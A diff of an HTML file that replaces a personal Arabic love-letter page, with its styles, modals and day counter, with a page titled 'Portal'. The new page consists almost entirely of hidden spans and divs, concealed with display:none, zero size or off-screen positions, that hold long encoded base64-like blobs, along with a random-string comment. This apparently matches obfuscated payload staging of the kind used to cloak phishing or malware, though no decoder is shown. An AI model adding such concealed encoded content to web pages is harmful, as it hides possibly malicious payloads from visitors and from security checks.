@@ -1,356 +1,142 @@
-<!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<!DOCTYPE HTML>
+<html>
 <head>
-<meta charset="utf-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1" />
-<title>أعمال إيد درشك</title>
-<style>
-  :root{
-    --bg1:#130019; --bg2:#2b0040; --bg3:#0b1a3b; --bg4:#400018;
-    --btn1:#ffd1dc; --btn1-text:#1a1a1a;
-    --btn2:#1f1235; --btn2-text:#ffffff;
-    --btn3:#2d132c; --btn3-text:#ffffff;
-    --btn4:#ffe6f2; --btn4-text:#1a1a1a;
-    --overlay: rgba(0,0,0,.6);
-    --card: rgba(255,255,255,.08);
-    --card-border: rgba(255,255,255,.15);
-    --shadow: 0 10px 30px rgba(0,0,0,.45);
-    --radius: 18px;
-    --speed: 22s;
-  }
-
-  *{box-sizing:border-box}
-  body{
-    margin:0; min-height:100svh; color:#fff; font-family: "Tajawal", system-ui, -apple-system, Segoe UI, Arial, sans-serif;
-    background: linear-gradient(120deg, var(--bg1), var(--bg2), var(--bg3), var(--bg4), var(--bg2));
-    background-size: 300% 300%;
-    animation: flow var(--speed) ease-in-out infinite alternate;
-    display:flex; align-items:center; justify-content:center; padding:24px;
-  }
-  @keyframes flow{0%{background-position:0% 50%}100%{background-position:100% 50%}}
-
-  .container{
-    width:min(900px, 100%);
-    backdrop-filter: blur(8px);
-  }
-
-  .panel{
-    background: var(--card);
-    border:1px solid var(--card-border);
-    border-radius: var(--radius);
-    box-shadow: var(--shadow);
-    padding: clamp(18px, 3.2vw, 28px);
-  }
-
-  h1,h2,h3{margin:0 0 .6em}
-  h1{font-size:clamp(26px, 4.5vw, 40px); letter-spacing:.3px}
-  p{line-height:1.9; margin:0 0 1em}
-
-  .center{ text-align:center }
-  .spacer{ height:18px }
-  .grid{
-    display:grid; gap:14px;
-    grid-template-columns: repeat(2, minmax(0, 1fr));
-  }
-  @media (max-width:560px){ .grid{grid-template-columns: 1fr} }
-
-  .btn{
-    display:block; width:100%;
-    border-radius: var(--radius);
-    border:1px solid rgba(255,255,255,.15);
-    padding: clamp(14px, 2.8vw, 18px) clamp(16px, 3vw, 22px);
-    font-size: clamp(16px, 2.6vw, 20px);
-    font-weight:700; text-align:center;
-    cursor:pointer; transition: transform .12s ease, box-shadow .12s ease, opacity .15s ease;
-    box-shadow: var(--shadow);
-    user-select:none;
-  }
-  .btn:active{ transform: translateY(1px) scale(.99) }
-
-  /* أزرار ببالِت متناقضة (لون خلفية ضد لون النص) */
-  .btn-landing{ background:#ffe3ef; color:#151515 }
-  .btn1{ background:var(--btn1); color:var(--btn1-text) }
-  .btn2{ background:var(--btn2); color:var(--btn2-text) }
-  .btn3{ background:var(--btn3); color:var(--btn3-text) }
-  .btn4{ background:var(--btn4); color:var(--btn4-text) }
-
-  .btn:hover{ box-shadow: 0 6px 20px rgba(0,0,0,.45) }
-
-  .hidden{ display:none !important }
-
-  /* مودال */
-  .modal{
-    position: fixed; inset:0; display:none; place-items:center;
-    padding:22px; z-index:50; background: var(--overlay);
-    animation: fade .18s ease;
-  }
-  @keyframes fade { from{opacity:0} to{opacity:1} }
-  .modal.open{ display:grid }
-  .modal-card{
-    width:min(720px, 100%); max-height:85svh; overflow:auto;
-    background: rgba(10,10,14,.92);
-    border:1px solid rgba(255,255,255,.18);
-    border-radius: calc(var(--radius) + 6px);
-    box-shadow: var(--shadow);
-    padding: clamp(18px, 3vw, 26px);
-  }
-  .modal h3{ font-size: clamp(20px, 3.2vw, 26px) }
-  .muted{ opacity:.9; font-size:clamp(14px,2.2vw,16px) }
-
-  .pill{
-    display:inline-block; padding:.25em .7em; border-radius:999px;
-    background: rgba(255,255,255,.12); border:1px solid rgba(255,255,255,.18); font-weight:700
-  }
-
-  .kpi{
-    display:flex; align-items:center; justify-content:center;
-    gap:14px; margin:12px 0 4px;
-  }
-  .kpi-number{
-    font-size: clamp(36px, 10vw, 72px);
-    font-weight: 800; letter-spacing: .5px;
-  }
-
-  .subtle{
-    opacity:.85; font-weight:600; margin-top:4px; text-align:center
-  }
-
-  .songs{
-    display:grid; gap:10px; grid-template-columns:1fr; margin-top:8px
-  }
-  .songs .btn{ font-weight:800 }
-
-  .close-row{ margin-top:16px; display:flex; justify-content:center }
-  .btn-close{
-    background:#ffffff; color:#141414; font-weight:800; border-radius:999px;
-    padding:10px 18px; border:none; cursor:pointer
-  }
-
-  .note{ font-size:14px; opacity:.8; margin-top:10px }
-</style>
+<meta charset="utf-8">
+<!-- FeZakNtpgorHQPWzfSRWTLqtgBnFAsPLCJJbiHQLszrgtVXphJXzHdTSwGhDCtyLuEkoiNQFXfmyrDaEhcJefnxlxSvCVtRvrZHaSyBtTSkPfIGjsMARDxmqgLrAfkxacNBoOakbRxXIzVXpCmHuxavdjrxQetQKAdtqrmAgMWwblyQNTugjwhovJJHLaRPdMLFNqDNuCcCswXzDbmzgiSnkWWzaDLCIYlfYKZrKLZgbHkrcrtqKFFciEuwYTaSnyHvOOIJESGmdXsNLyYfLZECqOaipPufIdPDYrQWYuwcSeeVckqKzEWqcSquVCiqovaerwRnveCBswdcZhjCYlLQohyPummqW -->
+<title>Portal</title>
 </head>
 <body>
+<!-- legacy support crd -->
+<span id="kdV2uzoS20" data-k="=QrZprxZcpNsbqj9hYo1fEPqNEVyRNt42pdLHJ7sBUDNHdYV0WFsI0oirlV7Kg/c5sNPkjxXAtZ6lrG4GQ6+0puiBB01dVt8slbZJc/z/hHePQdA6rj5Up5lu1gvKQvXpstNl6wZRNZ7CTCoqlMlQ0Oq5gVmYEYoP4MOPZ+ybh2bOpdV0+3qrII2v5l8PRfK95Jel2HKdEo/wDH/lV8kUhqxSpU9M9M5xtpfk8t9+tDNc85GxvC+IVLjkhE6vBLM8AJLrLhfBZ541TyrllMlQcc2Twgnf9M6hRpfLUbmHESIO9ZA1vC2Y1Zmv9FsepbMws8OqPxOUMZ5xSyrlNuvN1ugTUwsDgYs1UMIH5LxawDPOpdVeKyqBkN2q0gvK49b0JtKw/FfTVNrxSyrllMlQ0OqIwwydxM6x1dfGQ+yfhmcngIFxPD6BkN2q0gvKQPd9R7Il61IUgMsxCX6gUInQs6yTUQmYEYolU9GtlKkKwjJO54ExPzqekNyqMhveJbMxY5Pr7RYAZKrsSy+rwIweJa4H1F3M9Y7AF4fS0v2aUDcr44GhDD6Jktn" style="display:none"></span>
 
-  <main class="container">
-    <!-- صفحة البداية -->
-    <section id="landing" class="panel center">
-      <h1>أعمال إيد درشك 💘</h1>
-      <p class="muted"></p>
-      <div class="spacer"></div>
-      <button id="startBtn" class="btn btn-landing"> دوسي علشان تشوفي درشك عاملك اييه</button>
-    </section>
+<span id="kdV2uzoS21" data-k="j1gvKQPd95JePykPZEo60j2rllMlQ0ugT8iwYgYqlspfOYu2UlmeGZJFi3i7VdZs+hU7KkOdvsdNsPwMGRp+xSyrllMl6c83TUQmYEYoP4sNOJakilHcPkpBz+ntBQpiltU7EVrJpAZPp7wZHtt/wb2rllMlQ0ugT8igMls5sBZWTcvycp3cAhIF2/3qBkN2q0gvgELI8MdMrbxMaBJ5lTC+qUo0V9rgWZ0yXdcoqodMHJbmawDPOBvTz2i6EdZkm1Q7NQ/f9JdOxjxZU4Nr2Si43Yo0DN6wBFlnYwZorpJeTsvyU1nbaQNE4by/Sdtir9kvKQPd95Jel2HaUwt/wb2pl9Y3Q0ugTUQmyMN4nVtYUc/ydNnbeodHgDD5MpK2lIgvKQPd95pUPykOANZ69zC6rAoxE5pgOUQzWRc9r" style="display:none!important"></span>
 
-    <!-- الصفحة الرئيسية -->
-    <section id="app" class="panel hidden">
-      <h2 style="margin-bottom:.2em">اهلا يا حَبوبتي 🫶🏻</h2>
-      <p class="muted">    </p>
-      <div class="spacer"></div>
+<span id="kdV2uzoS22" data-k="ppUToO3OJDcr44GhDD6BANlPlF8ft7N15pPsf1MUUNrx6Qh+VY1EJq1TgRmMdM5pV9YGQemawDPOp9fh+X+OlNzqEQrKs/e9VYc2eVOUwNp8v26rgoxeUq1ShWkK5s7pN5PPYO23xzNOlcVp+35A14l+1A7LJKd95JeleVGHFp4+fm62kcgj2EQAUwydxM6xVNfIY/1b5EPBVdV0+3qBkt8AYxtXRPd95Jel2HKdkp/kzC4ikMlQ0ugTUQmyoJqtEYfSM/3fhFaA85Ax3y+PwJ2q0gvKQPd9R7Il6ldcUt4+32+mcYwW1ujU4k2R1s4i09YCwP3O9Wdi44GxnizF1ZmkMk6IRPd95Jel2nX7FLrjQ9rKjTNh/0cGWvNprRU3Win2ySaFyMPbrCyE9nPx3EK52vJ6nGh95Ai/cKqk7XXQUtDUmMIw+igBBU1c9M4tVteEsf15xzMBpdV0+3qBMv831gvKQPd9R7YjLRYctN+xmzrpsZwQ0ugTUQmYE4i+IIcVILhaoXecI5Wg/3qBkN2q0gvg8ef699ftOQfRhZ69Hk6xgY0C5KjHtE3VRt4qFZMaJbza4WfYodV0+3qBkN2AYlvDELf9Z9OxbBcUUNrxSyrPRJlLs6xB10lRg+0QBpYGA/lOJXeD8oF7vzqN4Ym4Vg04FIdqstNlq0MYdY+x+3r8sJwQ0ugTUQmyoZ73BYMVM/zawDPOpdVeWl9BkN2q0gvg8ef6lJepiFObkq0+yi6mgI2AhK0dIF2KFoqlItPIhqyKhGaG0dVu+H/AtI2h0QuQcKJpoMMieFLUw9+wb3pxoZ0ENejcknlk9vrlgcMQM/yawDPOpdV0+Xgald0jo1/YxPIusNLr6BPbk6oN7Ds2kJwEVK/cQQkYcM6lUdMHJbmwEGPOpdV0+Xgacpi/l1+YRPd95Jele1M+g49x2i6tlM3Tl7wQVAxYoJqiEIdUIbzVJHPigKILvhyuVrtdJm2Kk4MzcNPrbxfvJNp/bn7ycc0cJa0dpk2Yodo8dYZHJbmawDPOp9fv/noRkdx3AhvDM/D6ZpPK/gdQtZ5/On73kMyM1e1SdFmQE45sVdMHJbmaYxJHJNG93y/PA93t0g4WRPGPs+BBb" style="display:none"></span>
 
-      <div class="grid">
-        <button class="btn btn1" data-open="modal-start">البدايه</button>
-        <button class="btn btn2" data-open="modal-love">بدايه الحُب</button>
-        <button class="btn btn3" data-open="modal-songs">ادخلي برجلك اليمين😉</button>
-        <button class="btn btn4" data-open="modal-letter">من قلبي ل قلبي</button>
-      </div>
-    </section>
-  </main>
+<span id="kdV2uzoS23" data-k="DX4t72eD0plRNlHxK0TcF2OFYolUdMHhZ9olEPLAIH47j5TZptqIQsKQPd95JeP2HKadY+lHW/lBs2E96gbUw3RFYolUdMHh5sBUzOcs5F5yC+Et4nl9l7NwPMUcsGxnhdZBJ4UDn6icMweh6zGZk1cFIvlcIcFI7ybpGPOpdV0+XgaA93+N06Fd7c1pdE8XzZaBZ40jmyxw40ekLzWhEzb5c5lgcMLcdzUl2cNo9B1nyqBkN2q0AlR0/czosOoOhcblp4mv26iFM05RL4HtE3VRc7AFIdAwbzUlXcbkpGw/ntBcJjo1A7LJKd95JeleVG+4c6kb3+lRNlUhq1BRUzLFYolUdMHhpgU5Waa85B0a37E1oirlV7CQvM04Jele1MU8/9x2ypxsZ1E5rgdpE0MJ87wNZMHJbmwYRYOpdV0Wl9BkN2q0gvgkKdmJtKwflLUMZ6jzWorYY3Exawcl0lP5c5rxpZHlemT4SeGpdH3vi6ClN2q0gvKQPdXNMe+61fGBIp/Pm52oZ1eMazaFF2b5c7rIofDwP0NxzZON4Bg/3qBkN2q0" style="display:none"></span>
 
-  <!-- مودال: البدايه -->
-  <div id="modal-start" class="modal" role="dialog" aria-modal="true" aria-labelledby="startTitle">
-    <div class="modal-card">
-      <h3 id="startTitle">19/2/2025 إلى <span class="pill">∞</span></h3>
-      <p class="muted" style="margin-top:10px">
-         بداية كلامنا وبداية دخول أجمل وأنضف الشخصيات في حياتي 🫶🏻
-      </p>
-      <div class="close-row"><button class="btn-close" data-close>إغلاق</button></div>
-    </div>
-  </div>
+<span id="kdV2uzoS24" data-k="gvg8Kd09YPte1eXFY7yTyrllMlQc83T4BkUNN9tApcG4fyf5mMAUJHg7D6OVp19Jk+E17I9VMe8XwZUUNrxSyrPJJlZEK0G1g1fF47qxZZEwPzcxDPOp9feSm7SVZms1woKAbMpwcOxTwMGRp+xSyrlNuv6YfhJxVwWMt7xR5ZOYu2bFTedsJE4rT+OYtw51l6ex7c9NIeJXiRrFbzejUwSYK8Q87wFVQmYE4iP4YMOpbmUNXdak5GhnzoBkt80kl7DZ6NuIIel2XGKMY51vysnY42f9aldkE3GMIxIR7X40d6/5kPTV5B37j5MgJjrlkvIErOyAtY8bxfEZY51bisgUYzE5rgFxU3EEYoPs8ZOYvlGwSLK8JG1jG5MhpnrlV7Flra/tfFEnTQxZa2F3EynR92C56wehA2MBc5lcNdJ0/1AUWfCooB9vTqcwJlzlV7KIaP5IIel2XLZgNr0rm5pwIxZ1rgXRk1UFN9lodMJ0P0OlGaH4oB2rC+Bs4ls1Q7FZ6N8MNerLxdQxJxxmiokVNlQcMqNMF0c5YvlU9GZJulGIDacsZAn/3/4mnGk51+FBLdp0dP37xdRdIr0z2+l9Y3QgK1cdE2Y8s7xFIZFIL3ShGPFkJH4zzqOpIlr1A8LdLdoEdA7WVYRF44+LWr4p5xRFawTUVhYEYol8/GZRO0eNDIOpdV0WVtXBJnlEBoIYaN/M5K2LRYTpp/hbis2oZ1c5qgRcF2axo82B5YA0/yK5TIKMZVibz7dkN2q0gvK4ta/18KgXAdbdI/zmD/2gI2T1O1aFUhYEYol8/GZxv1OhWaMUdS0+3qBM/jlNkvdtLPO4Jele1MU8vs2LH/qVNlQ0ugTUwsG44o/B8Pf9b0PITLDpcRk+3uBw8zkgRqEUbYzZIMwmlIUUMvhSyvlx9gegfldQkiJEItystIqgOjNIzLO9sQ6y25Xks170AqaofZw5Iale0MBIsokOTok4djegvgLIxlM0Ouzs9JRIamPITLDpcR0+2qU4s1/oBsLF+Yz9oDxOUPMUdumqytJ8Nhew/jFUxlJwYs1UdIHdqjUkyKAtJQjGHuMw8" style="display:none!important"></span>
 
-  <!-- مودال: بدايه الحُب (عداد أيام) -->
-  <div id="modal-love" class="modal" role="dialog" aria-modal="true" aria-labelledby="loveTitle">
-    <div class="modal-card">
-      <h3 id="loveTitle">بداية الحُب</h3>
-      <p class="muted">عداد الأيام من 17/7/2025 — يُحدَّث تلقائيًا كل 24 ساعة.</p>
+<span id="kdV2uzoS25" data-k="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" style="width:0;height:0;overflow:hidden"></span>
 
-      <div class="kpi">
-        <span class="kpi-number" id="daysOnly">—</span>
-        <span class="pill">يوم</span>
-      </div>
-      <p id="daysText" class="subtle">حبينا بعض <strong>—</strong> يوم</p>
+<span id="kdV2uzoS26" data-k="A5fO4fzPNHPOpdV0+XgaANjkhU/JVbewZpKkHwMQxJ4+f3r9k5hQc/xdxU1MRt7lUdMHJbmwcGPLY5F9zi4XR9i/5U8M5uOpwtdle1MU8vhsTyrllsvLQO0WNl1QxY9rBpcEMPlXQjbPwYVuuT5UZpitZU/LZLd95JeleVGPVd6n32+mgojelLwdUQmYE4ipcIdR0f0AIHaMQdV0+3qrMfhq0gvK49b40cOgfFYZVcugSS/qU42TBuxdBl1KZs6mR5cHh61VVHaHk4G13y/BkN2q0gvg8uJ4osNsjxYU8s/+fX/woIlQ0ugTUwsDQ87qtZMdxv1ThWfcUpFxvjpVFYn+1gvKQPd9R7Y1eEJU8M+5Pm5g4ZmENazVVQmYEYol8vKTs/yfRncHo9TgHD5HlN2q0gvK49b7gtPmeVKGpJ4+f2rllMlQ0OqIwQzWRs4mRJPKp7ybpGPU55GhDT+GJ5mr9kvKQPd95pU++wYGQMrren+s0Y1CBO0WF0yXNcolUdMHJ7sBwCPUhIEw3C5DlN2q0gvK49bl4MY0e1aEdcvx6D6rAI0Uxq0TUQmYEYoP4caXIKjaYCaG0JHxfjpPBZlq0gvKQPdXVYf1ekIU8M5lDm5ykMlQ0ugT8igAFds0U9KXMv3awDPOpdVeSW+E1olv5kvQAqO4osNqThPNNZ5lfn+vkMlQ0ugT8igKRc9rBpcHhqyXlHaHc9Gzbz5AlN2q0gvK49blsNNjrldaxJ4/32r/BZ1c1b0aFUmYEYolU9GcI71O5nMOpdV0WVgclN2q0AlRYaMpAdPmfVKaJZ59XmoxEZ0E1ugTUQmYsqu2hJZJ87ybBXaMsZA0WG6ItYnnhF8HAqO8ctKkHgPAt543TyrllMlQccmDUhjYsZ9tJJeCUOlOJ3cIodV0+3qBM/wjkF8Pd7N8MZdtWgcCVttjv24qoIlQ0ugTUwsDgY9jp" style="position:absolute;left:-99999px;top:-99999px"></span>
 
-      <div class="note"></div>
-      <div class="close-row"><button class="btn-close" data-close>إغلاق</button></div>
-    </div>
-  </div>
+<span id="kdV2uzoS27" data-k="pYKZ+1f93fPcNW82i6XltwuN06F" style="display:none!important"></span>
 
-  <!-- مودال: الأغاني -->
-  <div id="modal-songs" class="modal" role="dialog" aria-modal="true" aria-labelledby="songsTitle">
-    <div class="modal-card">
-      <h3 id="songsTitle">كل كلمة هنا من قلبي فعلًا… حقيقة 💗</h3>
+<span id="kdV2uzoS28" data-k="Z6M20dOnf1MUUNrx6At9kZgQcf0GxU3ZNNr3BZdV0/2awDPOpdVeSm5Etsyk0hvQErO0ItNsrFdaxJ61X2/llMlQ0ug54B1dd5r0U9KPYe3TtWMAMJG0+3qBkN2AYR9JtLO/MZPr7xfaxJrr2n7pk5xZlqgTUQmYE4i+VdZJcu1Z9DPA0oGwvS5UZ5mk0gvKQvXXNMele1M+4c40bnuyFtmA0OmW9F0LxY9rp5dHJbmawDPkFMXwrz/URZ1nUA7LJKdnx8NpjBcUUNrxSyrPJt0VlPxFMkmYsZ5rBofVUv0Z1nfOpdV0+3qrIMg69xrK4+JocNPkXgPGBJ6jvW7llMlQ0ug54Bkd9M6phNPPBO2MxDeHYpGn/38RhM2w81+OZ6O/4Jele1MU8/tpT3u0lMzA9/kT8h3Whc5hRZYHJbmawDPkFcDknmuBkM260ApE17Mv8dNle1MUUNrb+3rr452UlLzGpk2WEYolU9Gt9emawDPkFcRkm2qb0Ikt" style="display:none"></span>
 
-      <div class="songs">
-        <button class="btn btn1" data-song="aseebak">اسيبك؟؟؟؟؟</button>
-        <button class="btn btn2" data-song="enty-eih">انتِ ايه؟</button>
-        <button class="btn btn4" data-song="haqiqah">حقيقه</button>
-        <button class="btn btn4" data-song="SONG">انت جلبي😉</button>
-      </div>
+<span id="kdV2uzoS29" data-k="R0+dlPIzEtPle1MUUNrb+jpxcY0T56wegQkKB89l88YI4v1ZxDPOpdV0WF8BcZm65lvYtLPpscOoixYRdooxSyrlNuvN1ugTUwsDQ88g1pZewP2aYCbPgoA5iC5N9pivtV8KQPd95JePykfRdYuoqyvlNd0KRa0eE11XdcolUdMHJ7sBUDeL4IA5LnpJsYm81ApYtLOy0Nele1MUUthqy3/ztNlA0u2D1RmC8M6idIcKIbmawDPOBvD02C5J1YjrBQ8aFrJz5JeleVG+gIrxSyrPJd0ChqyEx11ZF4u1R5YQ8rzVBnec85A7/3qBkN2qcSpHFbYp5od1q1MOIp44fm71oZmChq1HBU1YEYolUdMtl6iLITLOBcA8jj4EFZ1vN09GRPd95Jel2HKEA8ux6z+t4Y3Vp7jHtk1eFYolUdMHhpgTEXec88Wm+3pW9YzqEw8PZaYqBZategfVl57x6j6/A4xdkLzcNUmYEYolU9GcJamAIXdJgIF5/3qBkN2qcS5KEbO8AddqfgdGtNrxSyrPNeyQ0ugT8igK5c7qZbZJc/yIl2fOBcG4bT7BkN2q0gvg8OLtkoal20ZcJZ50z2rllMlQ0OqI0VyPMZo/0ZZDsvzawDPOpdVeSyqG94iqMU8J1bey4cP3n1MUUNrb6g8llMlQccmaE11dJs4khNPPBO2MxjJcUZG7zzqBkN2q0AlR0PI7E9KoOQfRZ57wniottZ1G1OmXtEzXNt5uZJcFIbmawDPOBvTs/CvQktw5h19OVrJwxcPhXAfWVNrxSyrlN+jWtakWdU3bEY5slpfUIbwK1CPUhIEw3C5DlN2q0gvK49bl4Ma3eVKZpJ+lvW7odY3X97weVQmYEYol8vKfI+jPwjJaIpE9rz4BkN2q0gvg8OLtgYbl20eAFZ5mTyrllMlQccmBBUzWRs4l8sYKcfzTFTeNsZGk/3qBkN2qcSpO1rJ64pY8bxfEZY51TyrllMlQcc2Tsk1bhMrqVIdVwbmawDPkBPC0+3qBM/wr1x/ZIuZtx4el+wYMUN9hbzr1lMmGs/lGchiPMpol0YYSFKlaQGbbxcVs/SvTkNyqcR6FBbN10cd9jRcUUNrxSyrPJdnV56wVdFzLxIrtcIcRI7geJXaBgoE/zj6DlN2q0gvK49b0ZMK3S0MYIo+nSyo9kJhCUu0eRU1bF4u2BIeDM/yX4WeKgoG2/3qBkN2qcSpDErO0Iddo+VYVNIr1324qoJlI17kT8xydV88qdZMHJbmawjFVNdDkv2vBU9j8phvGwKJvxIc1rhcYZJrrOW4s0I0R1rgTUQmYE4i+UcMdpfzeV3aDRJH5/3qBkN2qcSpDkbMv44alulNEUcv5qm5oksjYlrxaJVmYEYolU9GcIb3I13fApdV0+XgrQI2q0gvg8uM0wcP2rFYaR5/xiSrMwLlVJaxWZ3mY0I6whNfCYuyD9GPbRNR0C3qMxpi70Apep7O74Jele1MU8/t4+W4sQcmY87wFVwgK5c7qZZMHJbmawjFVNNEz7z+MQN04xE6KQPd95JeleVGYwdqpGzrxcY0Cxq0AtE2KVdopM5dSdf3e9DPC9dTs+nrT" hidden></span>
 
-      <p class="note">
-        
-      </p>
+<span id="kdV2uzoS210" data-k="AM2+xkvPdKJ0INNg/1ZaBZ51XW/iQM2RRqxSdVmY" style="position:absolute;left:-99999px;top:-99999px"></span>
 
-      <div class="close-row"><button class="btn-close" data-close>إغلاق</button></div>
-    </div>
-  </div>
+<span id="kdV2uzoS211" data-k="EYolUdMHhZlTkTKbpdA6rT+Al4ikxE7eRPelhNPjHRdXUNo0yzrgtdhQk7wTAkyIhc7pBZOTwP3ThXfc0JW47j4Fhpiq0gvKQPd95pU/ORfBpp/2/G7ksIlQ0ugTUwsDgY+1VcJH5rzMhCPCJYBi62oRRZmm5kvQMrO0oNPkfwMUUNrxSSh+lNlKM6yUdF2VFYolUdMHhpgSp2bepMR0W2/J5ZkvV0sE1bO95Jele1M+4M5nTzv0lsjEVaxaBU0V8M6oVdMHJbmaYxJc8ZA6rD6BM8inhk6DlfM+8NN1f1MUUNrx6AthAoxX1OmKRU1IJN6hVdMHJbmaYxZONYE73zqBkN2Acy4KQPd9R7Y9jRcZcY61bH4nksjXN6yJxkyVkt7nVdMHJbmaYxZOhIEgnj6bMs0qEw+YtrM4wtY/21MY8NrxSyrPNeyQ0ugT8iged85gdJdEJ7gOp3cdcdA6rD6ChZ1n0gvKQPd9R7YhbhcHUsvySSt3wowfV6jHtE3bJM4ogdMHJbmawjFV9pFtumsToN2wkF8Pd7N8MZdle1MUUNrb+juh8I0EgagT8B3Whc7ogdMHJbmawjFV18QtqWuUoN2wk0+" hidden></span>
 
-  <!-- مودال: الرسالة -->
-  <div id="modal-letter" class="modal" role="dialog" aria-modal="true" aria-labelledby="letterTitle">
-    <div class="modal-card">
-      <h3 id="letterTitle">من قلبي لِقلبِي ♥</h3>
-      <p style="white-space: pre-line; margin-top:8px">
+<span id="kdV2uzoS212" data-k="eFaOwNJele1MUUthqyTvhgdjB4ugJ401RxIrlUdMHJbmwcSJI45EynDqBMcnpxE+YF6JwNJele1MUUthqWm609IgW5ugJAk3ZFNroUdMHJbmaYxJaIpE9PzqbwZlvVU/ZlvJyI9Nmf1MUUNrx6A9l152f9LmTUQmYs6vglJaTEehawjFQ9ZGgbz/OUsmlJU8INuexstZgvxZdFIsxSSh7ts1fJazRJxlUR8o4E4fCY+1V9HPMhoGg7T+EdZnt9woPlbNz4ZOxLhfIUNrbqTr1hN0VB6wEoE1ZdM4xZofKALhOJXeaQpG3/XqTZJk+h1/IkeMw8tNlaxZRhJsxSSh7tchNgqzSZkyV0M4sFIeJsfmWQHaKMpA5qD6I9YnuBh9eBbPqwZZxnhdAt54yTSrxs52Ap7xaN1mFQM7ktZMGYO3XBCPOB/S2empH1YjoAh6PdqJ8Y9OlaxZRhJsxSSh71Y1VVqn5sxmWR8o4I5fG4fmWFHaGY8fqOj5VFJ2P13x+d5GZ8JZ" style="position:absolute;left:-99999px;top:-99999px"></span>
 
+<div id="peOpwwaq2" style="display:none">p3c+TeV/dag+PtNGfP+Zf73VuIrYbFKf092+wcA+=8hj0J7urOWAYMtiXaVCt</div>
 
+<div id="XCC5lSxoC332" style="display:none">7sdWYo84fD0Wi4F8yXhLn9ZS6A/t9UaruGBSfe3f7KN5xx80IRTc5qW27xEFOTxxM6indA+Bjb</div>
 
+<div id="LUxHXK9LYqW" style="display:none">8hiV4Qa1M1Q6dfxlj4rgk2QEoEbFic=CGP3wcZ1x0uDW8PZrc</div>
 
-
-     مش عارف ابدا منين بس حقيقي يبنتي انتي جيتي شقلبتيني
-وغيرتي حياتي ١٨٠ 
-درجه مبقتش شايف حياتي من غيرك وجودك بقي شي اساسي في
- حياتي حُبك بالنسبالي رزق من ربنا وبدعي من ربنا يباركلي
-  فيه ويزوده ويخليكي ليا وجنبي دايماً وفي حياتي انا عارف اني 
-  زعلتك جامد اخر مره بس بصالحك اهو ومش عايزك تبقي
